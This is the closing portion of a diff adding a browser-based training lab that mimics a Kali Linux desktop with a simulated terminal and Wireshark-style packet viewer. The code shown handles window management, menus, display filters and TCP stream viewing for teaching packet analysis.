+  const t=Q('#tasks');t.textContent='';
+  [[el.wT,'kali@kali: ~'],[el.wW,el.wtitle.textContent]].forEach(([w,n])=>{if(w.hidden)return;const on=w.classList.contains('front')&&!w.classList.contains('min'),b=E('button','task'+(on?' on':''),n);b.type='button';
+    b.onclick=()=>{if(on){w.classList.add('min');w.classList.remove('front');tasks()}else focusW(w)};t.appendChild(b)});
+}
+function ntf(m){const d=E('div','ntf',m);el.desk.appendChild(d);setTimeout(()=>d.remove(),2200)}
+function launch(w){if(w===el.wW){if(el.wW.hidden)openWS();else focusW(el.wW)}else{el.wT.hidden=false;focusW(el.wT);el.inp.focus()}}
+function drag(w){
+  const h=w.querySelector('.tb');w.addEventListener('pointerdown',()=>focusW(w),true);
+  h.addEventListener('pointerdown',e=>{
+    if(e.target.closest('button')||w.classList.contains('max')||innerWidth<=860)return;
+    const d=el.desk.getBoundingClientRect(),r=w.getBoundingClientRect(),ox=e.clientX-r.left,oy=e.clientY-r.top;
+    w.style.left=(r.left-d.left)+'px';w.style.top=(r.top-d.top)+'px';h.setPointerCapture(e.pointerId);
+    const mv=ev=>{w.style.left=Math.max(80-r.width,Math.min(d.width-80,ev.clientX-d.left-ox))+'px';w.style.top=Math.max(0,Math.min(d.height-30,ev.clientY-d.top-oy))+'px'};
+    const up=()=>{h.removeEventListener('pointermove',mv);h.removeEventListener('pointerup',up)};h.addEventListener('pointermove',mv);h.addEventListener('pointerup',up);
+  });
+  w.querySelectorAll('[data-a]').forEach(b=>b.addEventListener('click',()=>{
+    const a=b.dataset.a;
+    if(a==='min'){w.classList.add('min');w.classList.remove('front');tasks()}
+    else if(a==='max')w.classList.toggle('max');
+    else if(w===el.wW)closeWS();else{w.hidden=true;tasks()}
+  }));
+}
+drag(el.wT);drag(el.wW);
+/* applications menu */
+const KM=Q('#kmenuP');
+[['>_','Terminal Emulator',()=>launch(el.wT)],['\u25B3','Wireshark',()=>launch(el.wW)],null,
+ ...['01 - Information Gathering','02 - Vulnerability Analysis','03 - Web Application Analysis','04 - Database Assessment','05 - Password Attacks','06 - Wireless Attacks','07 - Reverse Engineering','08 - Exploitation Tools','09 - Sniffing & Spoofing','10 - Post Exploitation','11 - Forensics','12 - Reporting Tools','13 - Social Engineering Tools'].map(n=>['\u25B8',n,()=>ntf('Not installed in this lab. Try Terminal Emulator and Wireshark.'),1]),null,
+ ['\u23FB','Log Out (back to FilterDeck)',()=>{location.href='index.html'}]].forEach(i=>{
+  if(!i){KM.appendChild(document.createElement('hr'));return}
+  const b=E('button',i[3]?'dim':'');b.type='button';b.append(E('b',null,i[0]),i[1]);b.onclick=()=>{KM.hidden=true;i[2]()};KM.appendChild(b)});
+Q('#kmenu').onclick=e=>{e.stopPropagation();KM.hidden=!KM.hidden};
+Q('#qlT').onclick=()=>launch(el.wT);Q('#qlW').onclick=()=>launch(el.wW);
+document.querySelectorAll('.dicon').forEach(b=>b.addEventListener('dblclick',()=>ntf('Not available in this lab.')));
+document.addEventListener('click',()=>{el.ctx.hidden=true;KM.hidden=true});
+/* Wireshark controls */
+Q('#bS').onclick=startCap;Q('#bP').onclick=()=>{CAP.on=false;ui()};Q('#bR').onclick=startCap;
+Q('#bF').onclick=()=>{const p=SEL&&PK[+SEL.dataset.no-1];if(p&&p.L==='tcp')openFol(p.st);else{el.fmsg.textContent='Select a TCP packet first (a row in the packet list).'}};
+Q('#fa').onclick=applyF;Q('#fx').onclick=()=>{el.flt.value='';el.flt.className='';applyF()};
+el.flt.addEventListener('keydown',e=>{if(e.key==='Enter')applyF()});
+el.flt.addEventListener('input',()=>{try{compile(el.flt.value);el.flt.className=el.flt.value.trim()?'ok':'';el.fmsg.textContent=''}catch(e){el.flt.className='bad';el.fmsg.textContent=e.message}});
+el.fsel.addEventListener('change',()=>{if(el.fsel.value){el.flt.value=el.fsel.value;applyF()}el.fsel.selectedIndex=0});
+Q('#fcl').onclick=()=>{el.fol.hidden=true};Q('#fmode').onchange=renFol;
+Q('#ffo').onclick=()=>{el.flt.value='!(tcp.stream eq '+FID+')';applyF();el.fol.hidden=true};
+Q('#fpv').onclick=()=>{const s=streams(),i=s.indexOf(FID);if(i>0)openFol(s[i-1])};Q('#fnx').onclick=()=>{const s=streams(),i=s.indexOf(FID);if(i>=0&&i<s.length-1)openFol(s[i+1])};
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'){el.ctx.hidden=true;KM.hidden=true;if(!el.fol.hidden)el.fol.hidden=true}
+  if(e.ctrlKey&&e.altKey&&e.shiftKey&&e.key.toLowerCase()==='t')Q('#bF').click();
+  else if(e.ctrlKey&&e.altKey&&e.key.toLowerCase()==='t'){e.preventDefault();launch(el.wT)}
+});
+const tick=()=>{const d=new Date();el.clk.textContent=d.toLocaleDateString('en-GB',{weekday:'short',day:'2-digit',month:'short'})+'  '+d.toLocaleTimeString([],{hour:'2-digit',minute:'2-digit'})};tick();setInterval(tick,1000);
+out('Kali-style training terminal. Type "help" for commands.','dim');
+out('Step 1: type  wireshark  (or click the Wireshark icon in the top panel)','dim');out('Step 2: double-click an interface, e.g. any','dim');out('Step 3: click a "Try it" chip, or paste a whole SMTP session from the cheat sheet.','dim');
+setPS();focusW(el.wT);tasks();el.inp.focus();
+window.__labTest={compile,SIMS,PK,KNOWN};
+})();
+
+</script>
+</body>
+</html>
